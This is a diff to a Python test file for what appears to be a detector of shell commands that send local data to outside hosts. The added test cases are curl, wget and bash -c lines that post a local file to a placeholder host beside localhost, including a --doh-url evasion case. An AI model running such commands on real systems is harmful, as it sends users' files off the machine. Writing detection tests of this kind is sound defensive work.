@@ -222,6 +222,16 @@ def test_curl_to_this_pc_without_a_detour_is_still_left_alone():
     ("curl -K a.cfg -d @a.csv http://localhost:3000 https://example.com", "example.com"),
     ("wget -i list.txt http://localhost/x https://example.com/y", "example.com"),
     ("curl -x http://127.0.0.1:8 -d x http://localhost:3000 https://example.com", "example.com"),
+    # found beside finding 5: curl and wget take every loose word for an address, so one hides no other
+    *((line, "example.com") for line in (
+        "curl -d @a.csv http://localhost example.com", "curl -d @a.csv example.com http://localhost",
+        "curl example.com http://localhost -d @a.csv", "curl http://localhost example.com/in -d @a.csv",
+        "curl -d @a.csv http://localhost --next example.com", "curl -d @a.csv http://localhost -: example.com",
+        "curl -d @a.csv localhost:3000 example.com", "curl -d @a.csv http://localhost --retry-delay 5 example.com",
+        "curl -d @a.csv http://localhost example.com>out.txt", "wget --post-file=a.csv http://localhost example.com",
+        "wget example.com http://localhost --post-file a.csv", "bash -c 'curl -d @a.csv http://localhost example.com'")),
+    ("curl -d @a.csv http://localhost 203.0.113.9", "203.0.113.9"), ("curl -d @a.csv http://localhost backup:8080", "backup"),
+    ("curl -d @a.csv http://localhost --doh-url dns.example", "dns.example"),  # a switch that reaches elsewhere
     # brief 357: what httpie and xh are fed is the body
     ("xh example.com < a.csv", "example.com"), ("xh < a.csv example.com", "example.com"),
     ("xh example.com <<< text", "example.com"), ("xh example.com <<EOF\ntext\nEOF", "example.com"),
@@ -335,6 +345,10 @@ def test_other_programs_that_send_are_a_send(command, to):
     # review 399: an arrow stuck to a word; text in quotes that only looks like one
     "cat a | http https://example.com</dev/null", "xh localhost:3000<a.json", "http localhost:3000/api<a.json",
     "http -a '<me>' https://example.com", "http https://example.com>out.json", 'cmd /c "http https://example.com <NUL"',
+    "curl -d x http://localhost:3000 --retry-delay 5 --max-filesize 100 > out.json 2>&1", "curl -d x http://localhost:3000>o",
+    "curl -d x http://localhost:3000 localhost:3001 127.0.0.1:3002/x [::1]:3003", "curl -d x http://localhost:3000 2> err.txt",
+    "curl -sS -X POST http://localhost:3000/a -H 'A: b' -o out.json --max-redirs 3", "curl https://example.com example.org",
+    "wget --post-data=x http://localhost:3000 --waitretry 3",
     "wget -e robots=off -r https://example.com", "wget -erobots=off https://example.com", "aria2c -oindex.iso https://x.example/f",
     "aria2c -x16 -s16 https://example.com/f.iso", "aria2c -Uinternet https://example.com/f.iso",
     "Start-BitsTransfer -Source https://example.com/f -Destination f",
